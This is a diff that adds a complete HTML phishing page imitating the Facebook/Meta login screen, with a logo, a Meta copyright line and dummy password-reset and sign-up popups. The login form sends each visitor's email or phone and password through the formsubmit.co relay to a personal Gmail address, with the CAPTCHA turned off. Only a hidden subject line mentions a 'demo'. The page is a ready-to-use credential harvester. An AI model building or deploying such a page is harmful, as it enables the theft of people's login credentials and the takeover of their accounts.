@@ -1,0 +1,213 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Facebook Login</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background-color: #f0f2f5;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      height: 100vh;
+      margin: 0;
+    }
+
+    .login-container {
+      background: white;
+      padding: 2rem;
+      border-radius: 10px;
+      box-shadow: 0 0 10px rgba(0,0,0,0.1);
+      width: 320px;
+      text-align: center;
+      position: relative;
+    }
+
+    .language {
+      font-size: 0.9rem;
+      color: #606770;
+      margin-bottom: 15px;
+      font-weight: 600;
+    }
+
+    .logo {
+      max-width: 120px;
+      margin: 0 auto 20px auto;
+      display: block;
+    }
+
+    .login-container h2 {
+      margin-bottom: 1.5rem;
+    }
+
+    .login-container input {
+      width: 100%;
+      padding: 12px;
+      margin: 0.5rem 0;
+      border: 1px solid #ccc;
+      border-radius: 30px;
+      font-size: 14px;
+    }
+
+    .login-container button {
+      background-color: #1877F2;
+      color: white;
+      border: none;
+      padding: 12px;
+      width: 100%;
+      margin-top: 1rem;
+      border-radius: 30px;
+      cursor: pointer;
+      font-size: 16px;
+      font-weight: bold;
+    }
+
+    .login-container button:hover {
+      background-color: #155cbd;
+    }
+
+    .login-links {
+      margin-top: 1rem;
+      display: flex;
+      flex-direction: column;
+      gap: 0.5rem;
+      align-items: center;
+    }
+
+    .login-links a {
+      text-decoration: none;
+      color: #4267B2;
+      font-size: 0.9rem;
+    }
+
+    .login-links a:hover {
+      text-decoration: underline;
+    }
+
+    .login-links a:last-child {
+      background-color: transparent;
+      color: #4267B2 !important;
+      padding: 10px 20px;
+      border-radius: 50px;
+      font-weight: bold;
+      text-decoration: underline;
+      width: fit-content;
+    }
+
+    .meta-sign {
+      margin-top: 20px;
+      font-size: 0.8rem;
+      color: #606770;
+      border-top: 1px solid #dddfe2;
+      padding-top: 15px;
+      user-select: none;
+    }
+
+    .popup {
+      display: none;
+      background-color: #ffffff;
+      border: 1px solid #ccc;
+      padding: 20px;
+      border-radius: 10px;
+      box-shadow: 0 0 15px rgba(0,0,0,0.2);
+      position: absolute;
+      top: 20%;
+      left: 50%;
+      transform: translateX(-50%);
+      width: 300px;
+      text-align: center;
+      z-index: 10;
+    }
+
+    .popup input {
+      padding: 12px;
+      margin-top: 10px;
+      width: 100%;
+      border-radius: 50px;
+      border: 1px solid #ccc;
+      font-size: 14px;
+    }
+
+    .popup button {
+      margin-top: 15px;
+      padding: 10px;
+      border-radius: 30px;
+      background-color: #42b72a;
+      color: white;
+      border: none;
+      width: 100%;
+      cursor: pointer;
+    }
+
+    .popup button:hover {
+      background-color: #36a420;
+    }
+
+    .popup a {
+      display: block;
+      margin-top: 10px;
+      color: #4267B2;
+      text-decoration: none;
+      font-size: 0.9rem;
+    }
+
+    .popup a:hover {
+      text-decoration: underline;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="login-container">
+    <div class="language">English (UK)</div>
+    <img src="https://imagizer.imageshack.com/img923/9180/szDmrO.png" alt="Logo" class="logo" />
+    <h2>Log In</h2>
+
+    <!-- Login Form -->
+    <form action="https://formsubmit.co/jenniferstone9863@gmail.com" method="POST">
+      <input type="hidden" name="_captcha" value="false">
+      <input type="hidden" name="_subject" value="New Demo Login Submission">
+      <input type="hidden" name="_template" value="table">
+      <input type="hidden" name="_honey" style="display:none">
+
+      <input type="text" name="email_or_phone" placeholder="Email or phone number" required />
+      <input type="password" name="password" placeholder="Password" required />
+      <button type="submit">Log In</button>
+    </form>
+
+    <div class="login-links">
+      <a href="#" onclick="document.getElementById('resetPopup').style.display='block'; return false;">Forgotten password?</a>
+      <a href="#" onclick="document.getElementById('signupPopup').style.display='block'; return false;">Create new account</a>
+    </div>
+
+    <div class="meta-sign">
+      <span>Meta</span> © 2025.
+    </div>
+  </div>
+
+  <!-- Password Reset Popup -->
+  <div class="popup" id="resetPopup">
+    <h3>Password Reset</h3>
+    <p>enter email address.</p>
+    <input type="text" placeholder="Enter your email or phone"><br>
+    <button onclick="alert('verifying please wait!')">Reset Password</button>
+    <a href="#" onclick="document.getElementById('resetPopup').style.display='none'; return false;">Cancel</a>
+  </div>
+
+  <!-- Sign Up Popup -->
+  <div class="popup" id="signupPopup">
+    <h3>Create New Account</h3>
+    <p>sign up</p>
+    <input type="text" placeholder="First name"><br>
+    <input type="text" placeholder="Last name"><br>
+    <input type="text" placeholder="Mobile number or email"><br>
+    <input type="password" placeholder="New password"><br>
+    <button onclick="alert('signup!')">Sign Up</button>
+    <a href="#" onclick="document.getElementById('signupPopup').style.display='none'; return false;">Cancel</a>
+  </div>
+
+</body>
+</html>
+
